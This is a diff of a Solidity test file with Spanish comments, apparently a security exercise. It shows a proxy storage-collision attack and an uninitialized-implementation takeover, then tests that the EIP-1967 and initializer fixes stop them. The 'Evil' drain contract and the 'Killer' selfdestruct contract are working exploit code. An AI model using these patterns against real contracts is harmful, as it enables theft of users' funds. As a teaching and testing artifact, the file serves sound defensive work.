@@ -7,22 +7,26 @@ import {ProxyVulnerable} from "../src/E2_ProxyVulnerable.sol";
 import {ProxyFixed} from "../src/E2_ProxyFixed.sol";
 import {WalletLogic, WalletLogicFixed} from "../src/E2b_Initializer.sol";
 
-/// Código del atacante: no tiene variables de estado; sólo tiene sentido ejecutado por delegatecall.
+// Código del atacante: no tiene variables de estado y solo tiene sentido ejecutado por delegatecall.
 contract Evil {
+    // chau tus ETH
     function drain() external {
-        // En el contexto del proxy: address(this) = proxy, msg.sender = atacante.
+        // En el contexto del proxy address(this) = proxy, msg.sender = atacante.
         (bool ok,) = msg.sender.call{value: address(this).balance}("");
         require(ok, "drain failed");
     }
 }
 
-/// Implementación vacía para medir el overhead del proxy sin que la colisión altere la medición.
+// Implementación vacía para medir el overhead del proxy sin que la colisión altere la medición.
+// No toca storage, así que sirve para medir únicamente el costo del proxy en E2GasTes
 contract Noop {
     function ping() external pure returns (uint256) {
         return 1;
     }
 }
 
+// Se usa en la variante B para mostrar que el atacante ejecuta código arbitrario por delegatecall
+// y vacía el ETH de WalletLogic
 contract Killer {
     function kill(address payable to) external {
         selfdestruct(to);
@@ -40,16 +44,16 @@ contract E2Test is Test {
         LogicV1 logic = new LogicV1();
         vm.prank(deployer);
         ProxyVulnerable proxy = new ProxyVulnerable(address(logic));
-        vm.deal(address(proxy), 10 ether); // el proxy custodia fondos
+        vm.deal(address(proxy), 10 ether); // el proxy guarda los fondos
         Evil evil = new Evil();
 
-        // El "camino oficial" para cambiar la implementación está protegido...
+        // El legal para cambiar la implementación está protegido
         vm.prank(attacker);
         vm.expectRevert("only owner");
         proxy.upgradeTo(address(evil));
 
-        // ...pero una llamada "inocente" a una función pública de la lógica lo saltea:
-        // setValue escribe `value` en el slot 0, que en el proxy es `implementation`.
+        // usamos setValue para saltearnos el control de acceso
+        // setValue escribe value en el slot 0, que en el proxy es su implementation.
         vm.prank(attacker);
         LogicV1(address(proxy)).setValue(uint256(uint160(address(evil))));
         assertEq(proxy.implementation(), address(evil), "la implementacion fue pisada");
@@ -62,7 +66,7 @@ contract E2Test is Test {
     }
 
     // ---------------------------------------------------------------------
-    // A. El mismo ataque contra el fix: tiene que dar vuelta el resultado
+    // A. El mismo ataque contra el fix, tendria que mantener los ETH
     // ---------------------------------------------------------------------
     function test_E2_fix_eip1967_el_mismo_ataque_no_funciona() public {
         LogicV1 logic = new LogicV1();
@@ -73,12 +77,12 @@ contract E2Test is Test {
 
         vm.prank(attacker);
         LogicV1(address(proxy)).setValue(uint256(uint160(address(evil))));
-        // setValue escribió el slot 0 del proxy, que ahora es sólo `value`...
+        // setValue escribió el slot 0 del proxy pero ahora ahi no se encuentra la implementacion ni admin
         assertEq(LogicV1(address(proxy)).value(), uint256(uint160(address(evil))));
-        // ...y la implementación no se movió.
+        // la implementacion sigue en el Slot que le asignamos
         assertEq(proxy.implementation(), address(logic));
 
-        // drain() no existe en la lógica: el proxy revierte y los fondos siguen ahí.
+        // cuando atacante haga drain() el proxy revierte porque no tiene la logica
         vm.prank(attacker);
         vm.expectRevert();
         Evil(address(proxy)).drain();
@@ -86,7 +90,7 @@ contract E2Test is Test {
         assertEq(attacker.balance, 0);
     }
 
-    /// El uso legítimo sigue funcionando con el fix (no prohíbe nada de la lógica).
+    // El fix no nos cambia nada de el uso legitimo
     function test_E2_fix_el_uso_legitimo_y_el_upgrade_del_admin_siguen_andando() public {
         LogicV1 logic = new LogicV1();
         vm.prank(deployer);
@@ -104,7 +108,7 @@ contract E2Test is Test {
         assertEq(LogicV1(address(proxy)).value(), 42, "el estado sobrevive al upgrade");
     }
 
-    /// Los slots calculados coinciden con los del estandar EIP-1967.
+    // Los slots calculados coinciden con los del estandar EIP-1967.
     function test_E2_fix_los_slots_son_los_de_eip1967() public {
         LogicV1 logic = new LogicV1();
         vm.prank(deployer);
@@ -129,11 +133,11 @@ contract E2Test is Test {
         assertEq(logic.owner(), address(0), "la implementacion quedo sin inicializar");
 
         vm.prank(attacker);
-        logic.init(attacker); // cualquiera la inicializa
+        logic.init(attacker);               // cualquiera puede inicializarlo
         assertEq(logic.owner(), attacker);
 
         // y como owner ejecuta codigo arbitrario por delegatecall en el contexto de la implementacion:
-        // con este Killer se lleva el ETH que la implementacion tuviera.
+        // con este Killer se lleva el ETH.
         vm.deal(address(logic), 1 ether);
         Killer k = new Killer();
         vm.prank(attacker);
@@ -146,21 +150,21 @@ contract E2Test is Test {
         WalletLogicFixed logic = new WalletLogicFixed();
         ProxyFixed proxy = new ProxyFixed(address(logic));
         address alice = makeAddr("alice");
-        WalletLogicFixed(address(proxy)).init(alice); // por el proxy: una vez, anda
+        WalletLogicFixed(address(proxy)).init(alice);   // proxy se inicializa bien
         assertEq(WalletLogicFixed(address(proxy)).owner(), alice);
 
         vm.prank(attacker);
         vm.expectRevert("already initialized");
-        logic.init(attacker); // directo sobre la implementacion: bloqueado
+        logic.init(attacker); // intenta inicializar el atacante la implementacion
         vm.prank(attacker);
-        vm.expectRevert("delegatecall failed"); // el proxy no propaga el motivo ("already initialized")
+        vm.expectRevert("delegatecall failed"); // el proxy ya tiene el flag de inicializacion prendido por lo que revierte
         WalletLogicFixed(address(proxy)).init(attacker); // re-init del proxy: bloqueado
         assertEq(logic.owner(), address(0));
     }
 }
 
-/// Costo del fix, medido con las mismas condiciones: proxies desplegados en setUp
-/// (el test arranca "en frío") y una implementación que no toca storage.
+// Costo del fix, proxies desplegados en setUp (el test arranca "en frío") y una implementación 
+// que no toca storage.
 contract E2GasTest is Test {
     ProxyVulnerable pv;
     ProxyFixed pf;
